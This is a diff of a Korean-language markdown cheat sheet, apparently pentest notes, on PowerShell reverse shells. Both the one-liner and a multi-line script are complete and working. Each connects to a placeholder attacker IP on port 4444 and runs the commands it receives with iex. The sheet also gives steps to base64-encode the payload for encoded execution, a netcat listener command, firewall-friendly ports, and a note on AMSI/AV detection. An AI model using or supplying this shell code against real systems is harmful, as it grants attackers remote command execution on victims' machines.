@@ -7,17 +7,31 @@
 ## 기본 (한 줄)
 
 ```powershell
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<칼리IP>',4444);$stream =$client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i =$stream.Read($bytes, 0,$bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex$data 2>&1 | Out-String );$sendback2 =$sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<칼리IP>',4444);$stream =$client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i =$stream.Read($bytes, 0,$bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 =$sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
+-nop는 PowerShell 프로필을 읽지 않고, -c는 뒤의 명령을 실행한다. TcpClient가 리스너에 연결하고, Read()로 받은 명령을 iex가 실행한다. 실행 결과는 Write()로 연결에 다시 전송한다.
 
 ---
 
-## base64 인코딩 버전 (필터 우회)
-
+## UTF-16LE Base64 (인코딩 실행)
 ```bash
 # 칼리에서 인코딩 생성
-$cmd = '$client = New-Object System.Net.Sockets.TCPClient("<칼리IP>",4444);...'
-echo $cmd | iconv -t UTF-16LE | base64 -w0
+cat > reverse.ps1 <<'EOF'
+$client = New-Object System.Net.Sockets.TCPClient('<칼리IP>',4444)
+$stream = $client.GetStream()
+[byte[]]$bytes = 0..65535 | ForEach-Object { 0 }
+while (($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0) {
+    $data = (New-Object System.Text.ASCIIEncoding).GetString($bytes, 0, $i)
+    $sendback = (iex $data 2>&1 | Out-String)
+    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> '
+    $sendbyte = [text.encoding]::ASCII.GetBytes($sendback2)
+    $stream.Write($sendbyte, 0, $sendbyte.Length)
+    $stream.Flush()
+}
+$client.Close()
+EOF
+
+iconv -f UTF-8 -t UTF-16LE reverse.ps1 | base64 -w0
 ```
 
 ```bash
@@ -66,6 +80,6 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient..."
 
 ## 팁
 
-- AMSI/AV 탐지 시 base64 인코딩, 난독화 필요
+- `-enc`는 명령을 인코딩해 전달하는 옵션이며, Base64 인코딩이나 `-ep bypass`만으로 Defender/AMSI 탐지가 우회되지는 않음
 - 443, 80, 8080 포트가 방화벽 통과 유리
 - `rlwrap nc -lvnp 4444` 로 리스너 열면 편함
